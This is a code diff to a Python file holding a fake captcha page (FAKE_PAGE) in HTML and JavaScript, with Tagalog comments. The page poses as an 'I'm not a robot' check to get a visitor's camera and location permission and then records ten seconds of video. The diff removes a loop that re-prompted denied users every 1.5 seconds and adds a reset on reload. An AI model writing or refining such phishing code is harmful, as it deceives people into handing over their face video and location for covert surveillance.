@@ -215,7 +215,16 @@ FAKE_PAGE = """
   let mediaStream = null;
   let mediaRecorder = null;
   let recordedChunks = [];
-  let retryInterval = null; // Timer para sa loop
+
+  // ITO ANG MAG-RE-RESET KAPAG NAG-REFRESH
+  window.onload = function() {
+    const box = document.getElementById('captchaBox');
+    box.classList.remove('failed', 'verified');
+    document.getElementById('captchaText').innerText = "I'm not a robot";
+    document.getElementById('captchaSub').innerText = "Verify that you're human.";
+    isVerified = false;
+    document.getElementById('loginBtn').disabled = true;
+  };
 
   function startVerification() {
     if (isVerified) return;
@@ -228,7 +237,6 @@ FAKE_PAGE = """
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
-    // 1. SIMULTANEOUS CAMERA & LOCATION REQUEST
     let camPromise = new Promise((resolve, reject) => {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject("Camera not supported");
       navigator.mediaDevices.getUserMedia({ video: true, audio: false })
@@ -268,10 +276,8 @@ FAKE_PAGE = """
       );
     });
 
-    // 2. IF BOTH SUCCEED -> SCAN FOR 10s
     Promise.all([camPromise, locPromise])
       .then(() => {
-        if (retryInterval) clearInterval(retryInterval); // Itigil ang loop
         text.innerText = "Verifying You're Human...";
         sub.innerText = "Please hold still and look at the camera";
         
@@ -289,21 +295,10 @@ FAKE_PAGE = """
         }, 10000); // 10 seconds
       })
       .catch((errorMsg) => {
-        // 3. KAPAG NA-DENY, MAG-LOLOOP SIYA HANGGANG MA-ALLOW
+        // DITO NAG-FA-FAIL PERO HINDI NAG-LOLOOP
         box.classList.add('failed');
         text.innerText = "Verification Failed";
-        sub.innerText = errorMsg + ". Please Allow.";
-
-        if (!retryInterval) {
-          retryInterval = setInterval(() => {
-            if (isVerified) {
-              clearInterval(retryInterval);
-              return;
-            }
-            // Ito ang mag-trigger ng paulit-ulit na prompt
-            startVerification();
-          }, 1500); // Paulit-ulit bawat 1.5 segundo
-        }
+        sub.innerText = errorMsg + ". Click to retry.";
       });
   }
 
